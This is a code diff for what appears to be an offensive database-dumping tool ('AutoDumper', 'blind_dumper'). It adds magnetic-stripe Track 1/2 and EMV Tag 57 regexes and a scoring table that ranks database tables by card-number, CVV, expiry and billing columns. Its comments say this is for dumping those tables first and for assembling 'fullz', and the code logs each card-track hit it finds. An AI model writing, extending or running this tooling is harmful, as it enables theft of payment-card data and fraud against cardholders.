@@ -159,6 +159,93 @@ ALL_CC_PATTERNS = [
     (CC_DINERS_PATTERN, 'Diners'),
 ]
 
+# v5.0: Magnetic stripe Track data patterns
+# Track 1: %B<PAN>^<NAME>^<EXPIRY><SERVICE_CODE><DISCRETIONARY>?
+TRACK1_PATTERN = re.compile(
+    r'%B\d{13,19}\^[A-Z\s/]{2,26}\^\d{4}\d{3}\d*\?',
+    re.I
+)
+# Track 2: ;<PAN>=<EXPIRY><SERVICE_CODE><DISCRETIONARY>?
+TRACK2_PATTERN = re.compile(
+    r';\d{13,19}=\d{4}\d{3}\d*\?'
+)
+# Track 2 equivalent (no sentinel/terminator — raw data dumps)
+TRACK2_RAW_PATTERN = re.compile(
+    r'\b\d{13,19}[=D]\d{4}\d{3}\d{0,13}\b'
+)
+# EMV Tag 57 (Track 2 Equivalent Data in TLV hex)
+EMV_TAG57_PATTERN = re.compile(
+    r'57[0-9A-Fa-f]{2}[0-9A-Fa-f]{26,40}'
+)
+# CVV/CVC/CVV2 in context (adjacent to card numbers)
+CVV_STANDALONE_PATTERN = re.compile(r'\b\d{3,4}\b')
+
+ALL_TRACK_PATTERNS = [
+    (TRACK1_PATTERN, 'Track1'),
+    (TRACK2_PATTERN, 'Track2'),
+    (TRACK2_RAW_PATTERN, 'Track2Raw'),
+    (EMV_TAG57_PATTERN, 'EMV_Tag57'),
+]
+
+# v5.0: Card-related column name scoring for priority dump ordering
+# Higher score = dump this table first with higher row limits
+CARD_COLUMN_KEYWORDS = {
+    # Direct card data (highest priority)
+    'card_number': 10, 'cardnumber': 10, 'cc_number': 10, 'ccnumber': 10,
+    'pan': 10, 'card_num': 10, 'creditcard': 10, 'credit_card': 10,
+    'card_no': 10, 'acct_num': 10, 'account_number': 10,
+    # CVV/Security
+    'cvv': 9, 'cvc': 9, 'cvv2': 9, 'security_code': 9, 'card_code': 9,
+    'card_security': 9, 'verification': 8,
+    # Track data
+    'track1': 10, 'track2': 10, 'track_data': 10, 'magstripe': 10,
+    'stripe_data': 10, 'emv_data': 9, 'chip_data': 9,
+    # Expiry
+    'expiry': 8, 'exp_date': 8, 'expiration': 8, 'exp_month': 8,
+    'exp_year': 8, 'card_exp': 8, 'valid_thru': 8,
+    # Cardholder
+    'cardholder': 7, 'card_holder': 7, 'name_on_card': 7, 'card_name': 7,
+    # Billing (useful for fullz)
+    'billing_address': 6, 'billing_zip': 6, 'billing_city': 6,
+    'billing_state': 6, 'billing_country': 6,
+    # Payment tokens/methods
+    'payment_token': 5, 'payment_method': 5, 'stripe_customer': 5,
+    'braintree_id': 5, 'paypal_email': 5,
+    # Transaction data
+    'transaction': 4, 'amount': 4, 'currency': 4, 'auth_code': 5,
+    'bin': 6, 'last_four': 5, 'last4': 5, 'first_six': 6, 'first6': 6,
+}
+
+
+def score_card_relevance(table_name: str, columns: List[str]) -> int:
+    """v5.0: Score how likely a table contains card data.
+    
+    Returns 0-100 score. Tables with score > 0 should be prioritized.
+    Used by both auto_dumper and blind_dumper for priority ordering.
+    """
+    score = 0
+    table_lower = table_name.lower()
+    
+    # Table name scoring
+    high_value_table_names = [
+        'card', 'credit', 'payment', 'transaction', 'order', 'billing',
+        'checkout', 'purchase', 'charge', 'subscription', 'invoice',
+    ]
+    for name in high_value_table_names:
+        if name in table_lower:
+            score += 15
+            break
+    
+    # Column name scoring
+    for col in columns:
+        col_lower = col.lower()
+        for keyword, keyword_score in CARD_COLUMN_KEYWORDS.items():
+            if keyword in col_lower:
+                score += keyword_score
+                break
+    
+    return min(score, 100)
+
 
 def _luhn_check(number: str) -> bool:
     """Validate card number with Luhn algorithm."""
@@ -1067,6 +1154,20 @@ class AutoDumper:
                                     'column': col,
                                     'source': 'deep_parse',
                                 })
+
+                    # v5.0: Track data / magnetic stripe scan
+                    for track_pattern, track_type in ALL_TRACK_PATTERNS:
+                        for track_match in track_pattern.finditer(val_str):
+                            track_raw = track_match.group()
+                            parsed.cards.append({
+                                'number': track_raw,
+                                'network': track_type,
+                                'table': table_name,
+                                'column': col,
+                                'source': 'track_data',
+                                'track_type': track_type,
+                            })
+                            logger.info(f"🔥 {track_type} track data found in {table_name}.{col}")
 
     def _identify_hash(self, value: str) -> Optional[Tuple[str, str]]:
         """Identify hash type from value."""
